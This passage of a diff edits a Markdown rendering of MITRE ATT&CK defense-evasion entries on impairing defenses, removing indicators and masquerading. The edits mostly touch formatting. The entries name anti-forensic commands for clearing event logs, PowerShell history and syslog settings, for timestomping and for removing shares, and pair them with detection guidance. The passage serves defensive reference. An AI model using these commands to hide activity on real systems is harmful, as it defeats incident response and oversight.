 >> Monitor for modification of PowerShell command history settings through processes being created with <code>-HistorySaveStyle SaveNothing</code> command-line arguments and use of the PowerShell commands <code>Set-PSReadlineOption -HistorySaveStyle SaveNothing</code> and <code>Set-PSReadLineOption -HistorySavePath {File Path}</code>. Further, [Network Device CLI](https://attack.mitre.org/techniques/T1059/008) commands may also be used to clear or disable historical log data with built-in features native to the network device platform.  Monitor such command activity for unexpected or unauthorized use of commands being run by non-standard users from non-standard locations.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2673,7 +2505,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.006 - Impair Defenses: Indicator Blocking</summary>
@@ -2691,7 +2522,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> In the case of network-based reporting of indicators, an adversary may block traffic associated with reporting to prevent central analysis. This may be accomplished by many means, such as stopping a local process responsible for forwarding telemetry and/or creating a host-based firewall rule to block traffic to specific hosts responsible for aggregating events, such as security information and event management (SIEM) products.
 >> 
 >> In Linux environments, adversaries may disable or reconfigure log processing tools such as syslog or nxlog to inhibit detection and monitoring capabilities to facilitate follow on behaviors. (Citation: LemonDuck) ESXi also leverages syslog, which can be reconfigured via commands such as `esxcli system syslog config set` and `esxcli system syslog config reload`.(Citation: Google Cloud Threat Intelligence ESXi VIBs 2022)(Citation: Broadcom Configuring syslog on ESXi)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2699,8 +2529,7 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Detect lack of reported activity from a host sensor. Different methods of blocking may cause different disruptions in reporting. Systems may suddenly stop reporting all data or only certain kinds of data.
 >> 
 >> Depending on the types of host information collected, an analyst may be able to detect the event that triggered a process to stop or connection to be blocked. For example, Sysmon will log when its configuration state has changed (Event ID 16) and Windows Management Instrumentation (WMI) may be used to subscribe ETW providers that log any provider removal from a specific trace session. (Citation: Medium Event Tracing Tampering 2018) To detect changes in ETW you can also monitor the registry key which contains configurations for all ETW event providers: <code>HKLM\SYSTEM\CurrentControlSet\Control\WMI\Autologger\AUTOLOGGER_NAME\{PROVIDER_GUID}</code>
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2716,7 +2545,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.009 - Impair Defenses: Safe Mode Boot</summary>
@@ -2730,7 +2558,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Adversaries may abuse safe mode to disable endpoint defenses that may not start with a limited boot. Hosts can be forced into safe mode after the next reboot via modifications to Boot Configuration Data (BCD) stores, which are files that manage boot application settings.(Citation: Microsoft bcdedit 2021)
 >> 
 >> Adversaries may also add their malicious applications to the list of minimal services that start in safe mode by modifying relevant Registry values (i.e. [Modify Registry](https://attack.mitre.org/techniques/T1112)). Malicious [Component Object Model](https://attack.mitre.org/techniques/T1559/001) (COM) objects may also be registered and loaded in safe mode.(Citation: Sophos Snatch Ransomware 2019)(Citation: CyberArk Labs Safe Mode 2016)(Citation: Cybereason Nocturnus MedusaLocker 2020)(Citation: BleepingComputer REvil 2021)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2738,8 +2565,7 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Monitor Registry modification and additions for services that may start on safe mode. For example, a program can be forced to start on safe mode boot by adding a <code>\*</code> in front of the "Startup" value name: <code>HKLM\Software\Microsoft\Windows\CurrentVersion\Run\["\*Startup"="{Path}"]</code> or by adding a key to <code>HKLM\SYSTEM\CurrentControlSet\Control\SafeBoot\Minimal</code>.(Citation: BleepingComputer REvil 2021)(Citation: Sophos Snatch Ransomware 2019)
 >> 
 >> Monitor execution of processes and commands associated with making configuration changes to boot settings, such as <code>bcdedit.exe</code> and <code>bootcfg.exe</code>.(Citation: Microsoft bcdedit 2021)(Citation: Microsoft Bootcfg)(Citation: Sophos Snatch Ransomware 2019)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2755,7 +2581,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1562.011 - Impair Defenses: Spoof Security Alerting</summary>
@@ -2769,14 +2594,12 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >> Rather than or in addition to [Indicator Blocking](https://attack.mitre.org/techniques/T1562/006), an adversary can spoof positive affirmations that security tools are continuing to function even after legitimate security tools have been disabled (e.g., [Disable or Modify Tools](https://attack.mitre.org/techniques/T1562/001)). An adversary can also present a “healthy” system status even after infection. This can be abused to enable further malicious activity by delaying defender responses.
 >> 
 >> For example, adversaries may show a fake Windows Security GUI and tray icon with a “healthy” system status after Windows Defender and other system tools have been disabled.(Citation: BlackBasta)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2790,7 +2613,6 @@ Monitor environment variables and APIs that can be leveraged to disable security
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -2816,7 +2638,6 @@ There is the potential for multiple victims in campaigns involving impersonation
 <details><summary>Detection</summary>
 
 None
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -2848,7 +2669,6 @@ Removal of these indicators may interfere with event collection, reporting, or o
 <details><summary>Detection</summary>
 
 File system monitoring may be used to detect improper deletion or modification of indicator files.  Events not stored on the file system may require different detection mechanisms.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -2893,7 +2713,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >> The <code>PSReadLine</code> command history tracks the commands used in all PowerShell sessions and writes them to a file (<code>$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</code> by default). This history file is available to all sessions and contains all past history since the file is not deleted when the session ends.(Citation: Microsoft PowerShell Command History)
 >> 
 >> Adversaries may run the PowerShell command <code>Clear-History</code> to flush the entire command history from a current PowerShell session. This, however, will not delete/flush the <code>ConsoleHost_history.txt</code> file. Adversaries may also delete the <code>ConsoleHost_history.txt</code> file or edit its contents to hide PowerShell commands they have run.(Citation: Sophos PowerShell command audit)(Citation: Sophos PowerShell Command History Forensics)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -2901,8 +2720,7 @@ File system monitoring may be used to detect improper deletion or modification o
 >> User authentication, especially via remote terminal services like SSH, without new entries in that user's <code>~/.bash_history</code> is suspicious. Additionally, the removal/clearing of the <code>~/.bash_history</code> file can be an indicator of suspicious activity.
 >> 
 >> Monitor for suspicious modifications or deletion of <code>ConsoleHost_history.txt</code> and use of the <code>Clear-History</code> command.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2919,7 +2737,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.002 - Indicator Removal: Clear Linux or Mac System Logs</summary>
@@ -2937,14 +2754,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> * <code>/var/log/cron.log</code>: Crond logs
 >> * <code>/var/log/maillog</code>: Mail server logs
 >> * <code>/var/log/httpd/</code>: Web server access and error logs
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> File system monitoring may be used to detect improper deletion or modification of indicator files. Also monitor for suspicious processes interacting with log files.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2959,7 +2774,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.008 - Indicator Removal: Clear Mailbox Data</summary>
@@ -2973,14 +2787,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> Adversaries may manipulate emails and mailbox data to remove logs, artifacts, and metadata, such as evidence of [Phishing](https://attack.mitre.org/techniques/T1566)/[Internal Spearphishing](https://attack.mitre.org/techniques/T1534), [Email Collection](https://attack.mitre.org/techniques/T1114), [Mail Protocols](https://attack.mitre.org/techniques/T1071/003) for command and control, or email-based exfiltration such as [Exfiltration Over Alternative Protocol](https://attack.mitre.org/techniques/T1048). For example, to remove evidence on Exchange servers adversaries have used the <code>ExchangePowerShell</code> [PowerShell](https://attack.mitre.org/techniques/T1059/001) module, including <code>Remove-MailboxExportRequest</code> to remove evidence of mailbox exports.(Citation: Volexity SolarWinds)(Citation: ExchangePowerShell Module) On Linux and macOS, adversaries may also delete emails through a command line utility called <code>mail</code>  or use [AppleScript](https://attack.mitre.org/techniques/T1059/002) to interact with APIs on macOS.(Citation: Cybereason Cobalt Kitty 2017)(Citation: mailx man page)
 >> 
 >> Adversaries may also remove emails and metadata/headers indicative of spam or suspicious activity (for example, through the use of organization-wide transport rules) to reduce the likelihood of malicious emails being detected by security products.(Citation: Microsoft OAuth Spam 2022)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -2997,7 +2809,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.007 - Indicator Removal: Clear Network Connection History and Configurations</summary>
@@ -3017,14 +2828,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> Server Client\Cache\`.(Citation: Moran RDPieces) Similarly, macOS and Linux hosts may store information highlighting connection history in system logs (such as those stored in `/Library/Logs` and/or `/var/log/`).(Citation: Apple Culprit Access)(Citation: FreeDesktop Journal)(Citation: Apple Unified Log Analysis Remote Login and Screen Sharing)
 >> 
 >> Malicious network connections may also require changes to third-party applications or network configuration settings, such as [Disable or Modify System Firewall](https://attack.mitre.org/techniques/T1562/004) or tampering to enable [Proxy](https://attack.mitre.org/techniques/T1090). Adversaries may delete or modify this data to conceal indicators and/or impede defensive analysis.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3041,7 +2850,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.009 - Indicator Removal: Clear Persistence</summary>
@@ -3053,14 +2861,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> Adversaries may clear artifacts associated with previously established persistence on a host system to remove evidence of their activity. This may involve various actions, such as removing services, deleting executables, [Modify Registry](https://attack.mitre.org/techniques/T1112), [Plist File Modification](https://attack.mitre.org/techniques/T1647), or other methods of cleanup to prevent defenders from collecting evidence of their persistent presence.(Citation: Cylance Dust Storm) Adversaries may also delete accounts previously created to maintain persistence (i.e. [Create Account](https://attack.mitre.org/techniques/T1136)).(Citation: Talos - Cisco Attack 2022)
 >> 
 >> In some instances, artifacts of persistence may also be removed once an adversary’s persistence is executed in order to prevent errors with the new instance of the malware.(Citation: NCC Group Team9 June 2020)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3080,7 +2886,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.001 - Indicator Removal: Clear Windows Event Logs</summary>
@@ -3101,14 +2906,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> These logs may also be cleared through other mechanisms, such as the event viewer GUI or [PowerShell](https://attack.mitre.org/techniques/T1059/001). For example, adversaries may use the PowerShell command <code>Remove-EventLog -LogName Security</code> to delete the Security EventLog and after reboot, disable future logging.  Note: events may still be generated and logged in the .evtx file between the time the command is run and the reboot.(Citation: disable_win_evt_logging)
 >> 
 >> Adversaries may also attempt to clear logs by directly deleting the stored log files within `C:\Windows\System32\winevt\logs\`.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Deleting Windows event logs (via native binaries (Citation: Microsoft wevtutil Oct 2017), API functions (Citation: Microsoft EventLog.Clear), or [PowerShell](https://attack.mitre.org/techniques/T1059/001) (Citation: Microsoft Clear-EventLog)) may also generate an alterable event (Event ID 1102: "The audit log was cleared").
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3124,7 +2927,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.004 - Indicator Removal: File Deletion</summary>
@@ -3136,14 +2938,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> Adversaries may delete files left behind by the actions of their intrusion activity. Malware, tools, or other non-native files dropped or created on a system by an adversary (ex: [Ingress Tool Transfer](https://attack.mitre.org/techniques/T1105)) may leave traces to indicate to what was done within a network and how. Removal of these files can occur during an intrusion, or as part of a post-intrusion process to minimize the adversary's footprint.
 >> 
 >> There are tools available from the host operating system to perform cleanup, but adversaries may use other tools as well.(Citation: Microsoft SDelete July 2016) Examples of built-in [Command and Scripting Interpreter](https://attack.mitre.org/techniques/T1059) functions include <code>del</code> on Windows, <code>rm</code> or <code>unlink</code> on Linux and macOS, and `rm` on ESXi.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> It may be uncommon for events related to benign command-line functions such as DEL or third-party utilities or tools to be found in an environment, depending on the user base and how systems are typically used. Monitoring for command-line deletion functions to correlate with binaries or other files that an adversary may drop and remove may lead to detection of malicious activity. Another good practice is monitoring for known deletion and secure deletion tools that are not already on systems within an enterprise network that an adversary could introduce. Some monitoring tools may collect command-line arguments, but may not capture DEL commands since DEL is a native function within cmd.exe.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3157,7 +2957,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.005 - Indicator Removal: Network Share Connection Removal</summary>
@@ -3167,14 +2966,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >><details><summary>Description</summary>
 >>
 >> Adversaries may remove share connections that are no longer useful in order to clean up traces of their operation. Windows shared drive and [SMB/Windows Admin Shares](https://attack.mitre.org/techniques/T1021/002) connections can be removed when no longer needed. [Net](https://attack.mitre.org/software/S0039) is an example utility that can be used to remove network share connections with the <code>net use \\system\share /delete</code> command. (Citation: Technet Net Use)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Network share connections may be common depending on how an network environment is used. Monitor command-line invocation of <code>net use</code> commands associated with establishing and removing remote shares over SMB, including following best practices for detection of [Windows Admin Shares](https://attack.mitre.org/techniques/T1077). SMB traffic between systems may also be captured and decoded to look for related network share session and file transfer activity. Windows authentication logs are also useful in determining when authenticated network shares are established and by which account, and can be used to correlate network share activity to other events to investigate potentially malicious activity.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3190,7 +2987,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.010 - Indicator Removal: Relocate Malware</summary>
@@ -3204,14 +3000,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> Relocating malware may be a part of many actions intended to evade defenses. For example, adversaries may copy and rename payloads to better blend into the local environment (i.e., [Match Legitimate Resource Name or Location](https://attack.mitre.org/techniques/T1036/005)).(Citation: DFIR Report Trickbot June 2023) Payloads may also be repositioned to target [File/Path Exclusions](https://attack.mitre.org/techniques/T1564/012) as well as specific locations associated with establishing [Persistence](https://attack.mitre.org/tactics/TA0003).(Citation: Latrodectus APR 2024)
 >> 
 >> Relocating malicious payloads may also hinder defensive analysis, especially to separate these payloads from earlier events (such as [User Execution](https://attack.mitre.org/techniques/T1204) and [Phishing](https://attack.mitre.org/techniques/T1566)) that may have generated alerts or otherwise drawn attention from defenders.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3224,7 +3018,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1070.006 - Indicator Removal: Timestomp</summary>
@@ -3244,14 +3037,12 @@ File system monitoring may be used to detect improper deletion or modification o
 >> In Linux systems and on ESXi servers, threat actors may attempt to perform timestomping using commands such as `touch -a -m -t <timestamp> <filename>` (which sets access and modification times to a specific value) or `touch -r <filename> <filename>` (which sets access and modification times to match those of another file).(Citation: Inversecos Linux Timestomping)(Citation: Juniper Networks ESXi Backdoor 2022)
 >> 
 >> Timestomping may be used along with file name [Masquerading](https://attack.mitre.org/techniques/T1036) to hide malware and tools.(Citation: WindowsIR Anti-Forensic Techniques)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Forensic techniques exist to detect aspects of files that have had their timestamps modified. (Citation: WindowsIR Anti-Forensic Techniques) It may be possible to detect timestomping using file modification monitoring that collects information on file handle opens and can compare timestamp values.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3267,7 +3058,6 @@ File system monitoring may be used to detect improper deletion or modification o
 >>
 >>```
 >></details>
->
 ></details>
 >
 </details>
@@ -3287,7 +3077,6 @@ Adversaries may abuse these features for [Defense Evasion](https://attack.mitre.
 <details><summary>Detection</summary>
 
 Monitor and analyze logs from host-based detection mechanisms, such as Sysmon, for events such as process creations that include or are resulting from parameters associated with invoking programs/commands/files and/or spawning child processes/network connections. (Citation: RSA Forfiles Aug 2017)
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -3324,7 +3113,6 @@ Collect file hashes; file names that do not match their expected hash are suspec
 If file names are mismatched between the file name on disk and that of the binary's PE metadata, this is a likely indicator that a binary was renamed after it was compiled. Collecting and comparing disk and resource filenames for binaries by looking to see if the InternalName, OriginalFilename, and/or ProductName match what is expected could provide useful leads, but may not always be indicative of malicious activity. (Citation: Elastic Masquerade Ball) Do not focus on the possible names a file could have, but instead on the command-line arguments that are known to be used and are distinct because it will have a better rate of detection.(Citation: Twitter ItsReallyNick Masquerading Update)
 
 Look for indications of common characters that may indicate an attempt to trick users into misidentifying the file type, such as a space as the last character of a file name or the right-to-left override characters"\u202E", "[U+202E]", and "%E2%80%AE”.
-
 </details>
 
 <details><summary>Data Sources</summary>
@@ -3361,14 +3149,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> On Linux systems, adversaries may execute a series of [Native API](https://attack.mitre.org/techniques/T1106) calls to alter malware's process tree. For example, adversaries can execute their payload without any arguments, call the `fork()` API call twice, then have the parent process exit. This creates a grandchild process with no parent process that is immediately adopted by the `init` system process (PID 1), which successfully disconnects the execution of the adversary's payload from its previous process tree.
 >> 
 >> Another example is using the “daemon” syscall to detach from the current parent process and run in the background.(Citation: Sandfly BPFDoor 2022)(Citation: Microsoft XorDdos Linux Stealth 2022) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3382,7 +3168,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.007 - Masquerading: Double File Extension</summary>
@@ -3396,14 +3181,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Adversaries may abuse double extensions to attempt to conceal dangerous file types of payloads. A very common usage involves tricking a user into opening what they think is a benign file type but is actually executable code. Such files often pose as email attachments and allow an adversary to gain [Initial Access](https://attack.mitre.org/tactics/TA0001) into a user’s system via [Spearphishing Attachment](https://attack.mitre.org/techniques/T1566/001) then [User Execution](https://attack.mitre.org/techniques/T1204). For example, an executable file attachment named <code>Evil.txt.exe</code> may display as <code>Evil.txt</code> to a user. The user may then view it as a benign text file and open it, inadvertently executing the hidden malware.(Citation: SOCPrime DoubleExtension)
 >> 
 >> Common file types, such as text files (.txt, .doc, etc.) and image files (.jpg, .gif, etc.) are typically used as the first extension to appear benign. Executable extensions commonly regarded as dangerous, such as .exe, .lnk, .hta, and .scr, often appear as the second extension and true file type.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Monitor for files written to disk that contain two file extensions, particularly when the second is an executable.(Citation: Seqrite DoubleExtension)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3417,7 +3200,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.001 - Masquerading: Invalid Code Signature</summary>
@@ -3429,14 +3211,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Adversaries may attempt to mimic features of valid code signatures to increase the chance of deceiving a user, analyst, or tool. Code signing provides a level of authenticity on a binary from the developer and a guarantee that the binary has not been tampered with. Adversaries can copy the metadata and signature information from a signed program, then use it as a template for an unsigned program. Files with invalid code signatures will fail digital signature validation checks, but they may appear more legitimate to users and security tools may improperly handle these files.(Citation: Threatexpress MetaTwin 2017)
 >> 
 >> Unlike [Code Signing](https://attack.mitre.org/techniques/T1553/002), this activity will not result in a valid signature.
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Collect and analyze signing certificate metadata and check signature validity on software that executes within the environment, look for invalid signatures as well as unusual certificate characteristics and outliers.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3449,7 +3229,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.010 - Masquerading: Masquerade Account Name</summary>
@@ -3463,14 +3242,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Often, adversaries will attempt to masquerade as service accounts, such as those associated with legitimate software, data backups, or container cluster management.(Citation: Elastic CUBA Ransomware 2022)(Citation: Aquasec Kubernetes Attack 2023) They may also give accounts generic, trustworthy names, such as “admin”, “help”, or “root.”(Citation: Invictus IR Cloud Ransomware 2024) Sometimes adversaries may model account names off of those already existing in the system, as a follow-on behavior to [Account Discovery](https://attack.mitre.org/techniques/T1087).  
 >> 
 >> Note that this is distinct from [Impersonation](https://attack.mitre.org/techniques/T1656), which describes impersonating specific trusted individuals or organizations, rather than user or service account names.  
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3483,7 +3260,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.008 - Masquerading: Masquerade File Type</summary>
@@ -3499,14 +3275,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Common non-executable file types and extensions, such as text files (`.txt`) and image files (`.jpg`, `.gif`, etc.) may be typically treated as benign.  Based on this, adversaries may use a file extension to disguise malware, such as naming a PHP backdoor code with a file name of <code>test.gif</code>. A user may not know that a file is malicious due to the benign appearance and file extension.
 >> 
 >> Polygot files, which are files that have multiple different file types and that function differently based on the application that will execute them, may also be used to disguise malicious malware and capabilities.(Citation: polygot_icedID)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3520,7 +3294,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.004 - Masquerading: Masquerade Task or Service</summary>
@@ -3532,14 +3305,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Adversaries may attempt to manipulate the name of a task or service to make it appear legitimate or benign. Tasks/services executed by the Task Scheduler or systemd will typically be given a name and/or description.(Citation: TechNet Schtasks)(Citation: Systemd Service Units) Windows services will have a service name as well as a display name. Many benign tasks and services exist that have commonly associated names. Adversaries may give tasks or services names that are similar or identical to those of legitimate ones.
 >> 
 >> Tasks or services contain other fields, such as a description, that adversaries may attempt to make appear legitimate.(Citation: Palo Alto Shamoon Nov 2016)(Citation: Fysbis Dr Web Analysis)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> Look for changes to tasks and services that do not correlate with known software, patch cycles, etc. Suspicious program execution through scheduled tasks or services may show up as outlier processes that have not been seen before when compared against historical data. Monitor processes and command-line arguments for actions that could be taken to create tasks or services. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3556,7 +3327,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.005 - Masquerading: Match Legitimate Resource Name or Location</summary>
@@ -3568,7 +3338,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Adversaries may match or approximate the name or location of legitimate files, Registry keys, or other resources when naming/placing them. This is done for the sake of evading defenses and observation. 
 >> 
 >> This may be done by placing an executable in a commonly trusted directory (ex: under System32) or giving it the name of a legitimate, trusted program (ex: `svchost.exe`). Alternatively, a Windows Registry key may be given a close approximation to a key used by a legitimate program. In containerized environments, a threat actor may create a resource in a trusted namespace or one that matches the naming convention of a container pod or cluster.(Citation: Aquasec Kubernetes Backdoor 2023)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
@@ -3578,8 +3347,7 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> If file names are mismatched between the file name on disk and that of the binary's PE metadata, this is a likely indicator that a binary was renamed after it was compiled. Collecting and comparing disk and resource filenames for binaries by looking to see if the InternalName, OriginalFilename, and/or ProductName match what is expected could provide useful leads, but may not always be indicative of malicious activity. (Citation: Elastic Masquerade Ball) Do not focus on the possible names a file could have, but instead on the command-line arguments that are known to be used and are distinct because it will have a better rate of detection.(Citation: Twitter ItsReallyNick Masquerading Update)
 >> 
 >> In containerized environments, use image IDs and layer hashes to compare images instead of relying only on their names.(Citation: Docker Images) Monitor for the unexpected creation of new resources within your cluster in Kubernetes, especially those created by atypical users.
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3595,7 +3363,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.011 - Masquerading: Overwrite Process Arguments</summary>
@@ -3607,14 +3374,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >> Adversaries may modify a process's in-memory arguments to change its name in order to appear as a legitimate or benign process. On Linux, the operating system stores command-line arguments in the process’s stack and passes them to the `main()` function as the `argv` array. The first element, `argv[0]`, typically contains the process name or path - by default, the command used to actually start the process (e.g., `cat /etc/passwd`). By default, the Linux `/proc` filesystem uses this value to represent the process name. The `/proc/<PID>/cmdline` file reflects the contents of this memory, and tools like `ps` use it to display process information. Since arguments are stored in user-space memory at launch, this modification can be performed without elevated privileges. 
 >> 
 >> During runtime, adversaries can erase the memory used by all command-line arguments for a process, overwriting each argument string with null bytes. This removes evidence of how the process was originally launched. They can then write a spoofed string into the memory region previously occupied by `argv[0]` to mimic a benign command, such as `cat resolv.conf`. The new command-line string is reflected in `/proc/<PID>/cmdline` and displayed by tools like `ps`.(Citation: Sandfly BPFDoor 2022)(Citation: Microsoft XorDdos Linux Stealth 2022) 
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> None
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3627,7 +3392,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.003 - Masquerading: Rename Legitimate Utilities</summary>
@@ -3637,14 +3401,12 @@ Look for indications of common characters that may indicate an attempt to trick 
 >><details><summary>Description</summary>
 >>
 >> Adversaries may rename legitimate / system utilities to try to evade security mechanisms concerning the usage of those utilities. Security monitoring and control mechanisms may be in place for legitimate utilities adversaries are capable of abusing, including both built-in binaries and tools such as PSExec, AutoHotKey, and IronPython.(Citation: LOLBAS Main Site)(Citation: Huntress Python Malware 2025)(Citation: The DFIR Report AutoHotKey 2023)(Citation: Splunk Detect Renamed PSExec) It may be possible to bypass those security mechanisms by renaming the utility prior to utilization (ex: rename <code>rundll32.exe</code>).(Citation: Elastic Masquerade Ball) An alternative case occurs when a legitimate utility is copied or moved to a different directory and renamed to avoid detections based on these utilities executing from non-standard paths.(Citation: F-Secure CozyDuke)
->>
 >></details>
 >>
 >><details><summary>Detection</summary>
 >>
 >> If file names are mismatched between the file name on disk and that of the binary's PE metadata, this is a likely indicator that a binary was renamed after it was compiled. Collecting and comparing disk and resource filenames for binaries by looking to see if the InternalName, OriginalFilename, and/or ProductName match what is expected could provide useful leads, but may not always be indicative of malicious activity. (Citation: Elastic Masquerade Ball) Do not focus on the possible names a file could have, but instead on the command-line arguments that are known to be used and are distinct because it will have a better rate of detection.(Citation: Twitter ItsReallyNick Masquerading Update)
->>
->></details>
+>>>></details>
 >>
 >><details><summary>Data Sources</summary>
 >>
@@ -3660,7 +3422,6 @@ Look for indications of common characters that may indicate an attempt to trick 
 >>
 >>```
 >></details>
->
 ></details>
 >
 ><details><summary>T1036.002 - Masquerading: Right-to-Left Override</summary>
@@ -3672,14 +3433,12 @@ Look for indications of common characters that may indicate an attempt to trick 
